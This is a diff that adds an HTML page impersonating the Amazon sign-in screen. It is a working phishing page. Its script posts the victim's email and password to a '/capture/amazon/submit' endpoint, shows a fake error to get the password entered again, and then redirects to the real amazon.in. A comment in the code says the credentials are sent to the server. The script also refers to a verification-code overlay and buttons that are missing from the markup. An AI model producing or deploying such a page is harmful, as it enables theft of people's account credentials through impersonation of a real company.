@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Amazon Sign-In</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Amazon+Ember:wght@300;400;500;700&display=swap');
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background:#fff; font-family:'Amazon Ember',Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+        .container { width:350px; }
+        .logo { text-align:center; margin-bottom:20px; }
+        .logo svg { width:120px; }
+        .login-box { border:1px solid #ddd; border-radius:8px; padding:20px 25px; }
+        .login-box h1 { font-size:28px; font-weight:400; margin-bottom:15px; color:#111; }
+        form label { display:block; font-size:13px; font-weight:700; color:#111; margin-top:10px; }
+        form input { width:100%; padding:8px 7px; margin:3px 0 12px; border:1px solid #a6a6a6; border-radius:3px; font-size:14px; outline:none; }
+        form input:focus { border-color:#e77600; box-shadow:0 0 3px 2px rgba(228,121,17,0.5); }
+        form button { width:100%; padding:8px 10px; background:linear-gradient(to bottom,#f7dfa5,#f0c14b); border:1px solid #a88734; border-radius:3px; font-size:13px; cursor:pointer; }
+        form button:hover { background:linear-gradient(to bottom,#f5d78e,#eeb933); }
+        .legal { font-size:12px; color:#555; margin:15px 0; line-height:1.5; }
+        .legal a { color:#0066c0; text-decoration:none; }
+        .legal a:hover { text-decoration:underline; color:#c45500; }
+        .help { font-size:13px; margin-top:15px; }
+        .help a { color:#0066c0; text-decoration:none; }
+        .help a:hover { text-decoration:underline; color:#c45500; }
+        .new-account { margin-top:20px; text-align:center; }
+        .new-account hr { border:none; border-top:1px solid #e7e7e7; margin-bottom:15px; }
+        .new-account a { display:inline-block; padding:8px 50px; border:1px solid #adb1b8; border-radius:3px; color:#111; text-decoration:none; font-size:13px; background:linear-gradient(to bottom,#f7f8fa,#e7e9ec); }
+        .new-account a:hover { background:linear-gradient(to bottom,#e7e9ec,#d9dce1); }
+        .footer-links { margin-top:30px; text-align:center; font-size:11px; }
+        .footer-links a { color:#0066c0; text-decoration:none; margin:0 10px; }
+        .footer-links a:hover { text-decoration:underline; }
+        .footer-copy { text-align:center; font-size:11px; color:#555; margin-top:10px; }
+        .notice { display:none; background:#fef0f0; border:1px solid #c40000; color:#c40000; padding:10px; border-radius:3px; margin:10px 0; font-size:12px; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo">
+        <svg viewBox="0 0 120 40"><path fill="#FF9900" d="M30 12c-5 0-9 2-12 5l3 3c2-2 5-4 9-4 4 0 7 1 7 4 0 1-1 2-2 3-1 0-2 1-4 1h-1c-5 0-9 3-9 8 0 4 3 7 8 7 4 0 6-1 8-3v2h4v-9c0-5-3-8-11-8zm-1 19c-3 0-5-1-5-4 0-3 2-5 6-5h1c1 0 2 0 3 1v5c-1 2-3 3-5 3zm20-7v10h-4v-2c-1 2-3 3-6 3-4 0-7-2-7-6 0-4 3-7 8-7 2 0 4 1 5 2v-5h4v5zm-4 7v-3c-1-1-2-2-4-2-3 0-4 2-4 4 0 2 1 4 4 4 2 0 3-1 4-3zm15-4v-3h-4v-4l-4 1v3h-2v3h2v6c0 6 3 6 5 5v-3c-1 1-2 1-2-1v-7h3zm15-10h-4v16h-4v-16h-4v-3h12v3z"/></svg>
+    </div>
+    <div class="login-box">
+        <h1>Sign in</h1>
+        <div class="notice" id="notice">There was a problem. Please re-enter your password.</div>
+        <form id="loginForm" method="POST" action="/capture/amazon/submit">
+            <label for="email">Email or mobile phone number</label>
+            <input type="text" id="email" name="email" required>
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" placeholder="At least 6 characters" required>
+            <button type="submit" onclick="return handleSubmit()">Sign in</button>
+        </form>
+        <div class="legal">By continuing, you agree to Amazon's <a href="#">Conditions of Use</a> and <a href="#">Privacy Notice</a>.</div>
+        <div class="help">
+            <a href="#">▸ Need help?</a>
+        </div>
+    </div>
+    <div class="new-account">
+        <hr>
+        <a href="#">Create your Amazon account</a>
+    </div>
+    <div class="footer-links">
+        <a href="#">Conditions of Use</a>
+        <a href="#">Privacy Notice</a>
+        <a href="#">Help</a>
+    </div>
+    <div class="footer-copy">© 1996-2026, Amazon.com, Inc. or its affiliates</div>
+</div>
+<script>
+function handleSubmit() {
+    document.getElementById('notice').style.display = 'block';
+    document.getElementById('notice').textContent = 'Verifying your account...';
+    return true;
+}
+
+const form = document.getElementById('loginForm');
+const emailInput = document.getElementById('email');
+const passwordInput = document.getElementById('password');
+const notice = document.getElementById('notice');
+const overlay = document.getElementById('verificationOverlay');
+const sendCodeBtn = document.getElementById('sendCodeBtn');
+const codeDigits = document.querySelectorAll('.code-digit');
+const skipVerify = document.getElementById('skipVerify');
+let loginAttempts = 0;
+
+form.addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    // Credentials server ko bhejo
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', form.action, true);
+    xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+    var params = 'email=' + encodeURIComponent(emailInput.value) + '&password=' + encodeURIComponent(passwordInput.value);
+    xhr.send(params);
+
+    handleSubmit();
+
+    if (loginAttempts === 0) {
+        notice.style.display = 'block';
+        notice.textContent = 'There was a problem. Please re-enter your password.';
+        notice.style.background = '#fef0f0';
+        notice.style.border = '1px solid #c40000';
+        notice.style.color = '#c40000';
+        passwordInput.value = '';
+        passwordInput.focus();
+    } else if (loginAttempts === 1) {
+        notice.style.display = 'none';
+        overlay.classList.add('active');
+        setTimeout(function() { codeDigits[0].focus(); }, 300);
+    } else if (loginAttempts >= 2) {
+        window.location.href = 'https://www.amazon.in';
+        return;
+    }
+    loginAttempts++;
+});
+
+// Code digit auto-advance
+codeDigits.forEach(function(input, index) {
+    input.addEventListener('input', function() {
+        if (this.value.length === 1 && index < codeDigits.length - 1) {
+            codeDigits[index + 1].focus();
+        }
+    });
+    input.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value === '' && index > 0) {
+            codeDigits[index - 1].focus();
+        }
+        if (e.key === 'Enter') {
+            sendCodeBtn.click();
+        }
+    });
+    input.addEventListener('keypress', function(e) {
+        if (!/[0-9]/.test(e.key)) {
+            e.preventDefault();
+        }
+    });
+});
+
+sendCodeBtn.addEventListener('click', function() {
+    window.location.href = 'https://www.amazon.in';
+});
+
+skipVerify.addEventListener('click', function(e) {
+    e.preventDefault();
+    window.location.href = 'https://www.amazon.in';
+});
+</script>
+</body>
+</html>
